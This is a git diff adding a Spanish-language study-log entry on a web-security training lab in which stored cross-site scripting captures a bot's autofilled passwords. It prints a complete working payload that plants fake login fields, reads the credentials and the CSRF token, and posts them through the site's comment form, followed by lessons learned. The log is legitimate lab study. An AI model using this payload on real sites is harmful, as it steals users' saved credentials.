@@ -1,8 +1,8 @@
 # Bitácora de Aprendizaje — DevSecOps Lab
 
-## 📍 Estado actual (actualizado: 2026-11-28)
+## 📍 Estado actual (actualizado: 2026-12-01)
 - **Módulo en curso:** XSS ▶️ → siguiente: **CSRF**
-- **Último lab:** Stored XSS into HTML context with nothing encoded (30-11)
+- **Último lab:** Exploiting cross-site scripting to capture passwords (01-12)
 - **Progreso Fase 1:** SQLi ✅ · Access Control ✅ · Authentication ✅ · JWT ✅ · OAuth ✅ · XSS ▶️ · CSRF · SSRF · XXE
 
 ## 🗂️ Índice
@@ -1393,3 +1393,51 @@ Completados los labs de SQLi que la plataforma no tenía marcados (WHERE/hidden 
 - **Defensa (.NET):** misma raíz que el reflejado — **output encoding** al pintar el comentario (`@variable`
   en Razor codifica; nunca `@Html.Raw()` sobre input de usuario). Clave: codificar **al mostrar**, no solo al
   guardar (el mismo dato puede ir a contextos distintos). Capa extra: CSP.
+
+###  2026-12-01 — Lab: Exploiting cross-site scripting to capture passwords
+**Módulo:** XSS · **Tipo:** Stored · **Contexto:** HTML body · **Defensa:** ninguna
+
+**Objetivo:** robar las credenciales que el gestor de contraseñas del navegador de
+la víctima autorrellena, sin Burp Collaborator (vía alternativa XSS → CSRF).
+
+**Idea clave:** inyectar en un comentario unos campos que imiten el formulario de
+login. El password manager del bot los autorrellena (usuario + contraseña). Un
+`onchange` en el campo password detecta el autorrelleno, lee ambos valores y los
+exfiltra con un self-POST al endpoint de comentarios del propio sitio, reutilizando
+el token csrf.
+
+**Payload:**
+~~~html
+<input type="text" name="username">
+<input type="password" name="password" onchange="hax()">
+<script>
+function hax() {
+  var token    = document.getElementsByName('csrf')[0].value;
+  var username = document.getElementsByName('username')[0].value;
+  var password = document.getElementsByName('password')[0].value;
+  var data = new FormData();
+  data.append('csrf', token);
+  data.append('postId', 9);
+  data.append('comment', `${username} : ${password}`);
+  data.append('name', 'victim');
+  data.append('email', 'z3nsh3ll@googlemail.com');
+  data.append('website', 'http://www.zenshell.ninja');
+  fetch('/post/comment', { method: 'POST', mode: 'no-cors', body: data });
+}
+</script>
+~~~
+
+**Resultado:** `administrator : <redactado>` → credenciales del admin capturadas, lab resuelto.
+
+**Errores por el camino (lecciones):**
+1. **No separar responsabilidades.** Mezclaba mentalmente el formulario y la captura
+   en una sola pieza. Clic: son dos piezas — los campos disparan el autofill, el
+   script lo recoge; el `onchange` es el puente que las une.
+2. **Reutilizar código sin adaptarlo.** Copié el payload del lab de cookies y olvidé
+   cambiar el `append('comment', …)`: seguía mandando `document.cookie` en vez de
+   `usuario:password`. Revisa campo por campo qué envías al reaprovechar un exploit.
+3. **Sintaxis.** Las comillas del template literal `${username} : ${password}`.
+
+**Patrón madre:** un ataque = canal de captura + canal de salida. Tenía la salida
+(self-POST, ya dominada) y me faltaba la captura; el fallo estaba en no distinguir
+las dos mitades.
